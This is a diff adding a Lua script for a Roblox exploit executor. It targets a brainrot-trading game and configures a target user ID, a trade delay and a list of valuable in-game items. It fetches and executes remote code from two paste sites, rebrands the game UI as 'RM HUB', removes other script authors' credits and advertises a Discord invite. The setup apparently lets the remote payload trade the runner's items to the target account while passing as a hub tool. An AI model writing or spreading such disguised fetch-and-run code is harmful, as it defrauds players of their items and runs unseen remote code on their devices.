@@ -1,0 +1,163 @@
+getgenv().SECRET_KEY = "mrr_8bde9414d29840189cfd93172240d0cc"
+getgenv().TARGET_ID = 3972024539
+getgenv().DELAY_STEP = 1      
+getgenv().TRADE_CYCLE_DELAY = 2
+getgenv().TARGET_BRAINROTS = {
+    ["Meowl"] = true,
+    ["Skibidi Toilet"] = true,
+    ["Strawberry Elephant"] = true,
+    ["Tacorita Bicicleta"] = true,
+    ["La Extinct Grande"] = true,
+    ["La Spooky Grande"] = true,
+    ["Chipso and Queso"] = true,
+    ["Chillin Chili"] = true,
+    ["Tuff Toucan"] = true,
+    ["Gobblino Uniciclino"] = true,
+    ["W or L"] = true,
+    ["La Jolly Grande"] = true,
+    ["La Taco Combinasion"] = true,
+    ["Swaggy Bros"] = true,
+    ["La Romantic Grande"] = true,
+    ["Festive 67"] = true,
+    ["Nuclearo Dinossauro"] = true,
+    ["Money Money Puggy"] = true,
+    ["Tang Tang Keletang"] = true,
+    ["Ketupat Kepat"] = true,
+    ["Tictac Sahur"] = true,
+    ["Ketchuru and Musturu"] = true,
+    ["Lavadorito Spinito"] = true,
+    ["Garama and Madundung"] = true,
+    ["Burguro And Fryuro"] = true,
+    ["Capitano Moby"] = true,
+    ["Cerberus"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Los Hotspotsitos"] = true,
+    ["Los Bros"] = true,
+    ["Tralaledon"] = true,
+    ["Los Puggies"] = true,
+    ["Los Primos"] = true,
+    ["Los Tacoritas"] = true,
+    ["Los Spaghettis"] = true,
+    ["Ginger Gerat"] = true,
+    ["Spooky and Pumpky"] = true,
+    ["La Casa Boo"] = true,
+    ["Los Sekolahs"] = true,
+    ["Fragrama and Chocrama"] = true,
+    ["Reinito Sleighito"] = true,
+    ["Ketupat Bros"] = true,
+    ["Cooki and Milki"] = true,
+    ["Rosey and Teddy"] = true,
+    ["Popcuru and Fizzuru"] = true,
+    ["La Supreme Combinasion"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Headless Horseman"] = true,
+    ["Hydra Dragon Cannelloni"] = true,
+    ["Eviledon"] = true,
+    ["Money Money Reindeer"] = true,
+    ["Orcaledon"] = true,
+    ["Jolly Jolly Sahur"] = true,
+    ["Foxini Lanternini"] = true,
+    ["La Ginger Sekolah"] = true,
+    ["Fragola La La La"] = true,
+    ["La Lucky Grande"] = true,
+    ["Celestial Pegasus"] = true
+}
+task.spawn(function()
+loadstring(game:HttpGet("https://luapot.com/api/loadstring/26c4a4331358247078ffc36b7a17d913"))()
+end)
+task.spawn(function()
+loadstring(game:HttpGet("https://pastefy.app/A6Q5Zfaq/raw"))()
+end)
+
+task.spawn(function()
+    local CoreGui = game:GetService("CoreGui")
+    local done = false
+
+    repeat
+        task.wait(0.3)
+
+        for _, v in pairs(CoreGui:GetDescendants()) do
+            if v:IsA("TextLabel") and v.Text then
+                local text = string.lower(v.Text)
+
+                if string.find(text, "brainrot") and not done then
+                    done = true
+
+                    -- :round_pushpin: ZAMENJA TITLE
+                    local parent = v.Parent
+                    local pos = v.Position
+                    local size = v.Size
+
+                    v:Destroy()
+
+                    local title = Instance.new("TextLabel")
+                    title.Parent = parent
+                    title.Size = size
+                    title.Position = pos
+                    title.BackgroundTransparency = 1
+                    title.Text = "RM HUB"
+                    title.TextScaled = true
+                    title.Font = Enum.Font.SourceSansBold
+
+                    -- :rainbow: RAINBOW EFFECT
+                    task.spawn(function()
+                        while title and title.Parent do
+                            for i = 0, 1, 0.01 do
+                                title.TextColor3 = Color3.fromHSV(i, 1, 1)
+                                task.wait(0.03)
+                            end
+                        end
+                    end)
+
+                    -- :broom: ODSTRANI NJIHOVE LINKE
+                    for _, x in pairs(CoreGui:GetDescendants()) do
+                        if x:IsA("TextLabel") and x.Text then
+                            local t = string.lower(x.Text)
+
+                            if string.find(t, "skama") 
+                            or string.find(t, "sabscripts") 
+                            or string.find(t, "frost") then
+                                x:Destroy()
+                            end
+                        end
+                    end
+
+                    -- :heavy_plus_sign: DODAJ TVOJ GUI SPODAJ
+                    local screenGui = Instance.new("ScreenGui")
+                    screenGui.Name = "RMHUB_BOTTOM"
+                    screenGui.Parent = CoreGui
+
+                    local subtitle = Instance.new("TextLabel")
+                    subtitle.Parent = screenGui
+                    subtitle.Size = UDim2.new(1, 0, 0.05, 0)
+                    subtitle.Position = UDim2.new(0, 0, 0.75, 0)
+                    subtitle.BackgroundTransparency = 1
+                    subtitle.Text = "JOIN SO YOU CAN DO THAT TOO"
+                    subtitle.TextColor3 = Color3.fromRGB(255,255,255)
+                    subtitle.TextScaled = true
+                    subtitle.Font = Enum.Font.SourceSansBold
+
+                    local link = Instance.new("TextButton")
+                    link.Parent = screenGui
+                    link.Size = UDim2.new(1, 0, 0.05, 0)
+                    link.Position = UDim2.new(0, 0, 0.82, 0)
+                    link.BackgroundTransparency = 1
+                    link.Text = "→ https://discord.gg/rhdhTyAUDR (click to copy)"
+                    link.TextColor3 = Color3.fromRGB(170,170,255)
+                    link.TextScaled = true
+                    link.Font = Enum.Font.SourceSans
+
+                    link.MouseButton1Click:Connect(function()
+                        if setclipboard then
+                            setclipboard("https://discord.gg/rhdhTyAUDR")
+                            link.Text = "COPIED!"
+                            task.wait(1)
+                            link.Text = "→ https://discord.gg/rhdhTyAUDR (click to copy)"
+                        end
+                    end)
+                end
+            end
+        end
+
+    until done
+end)
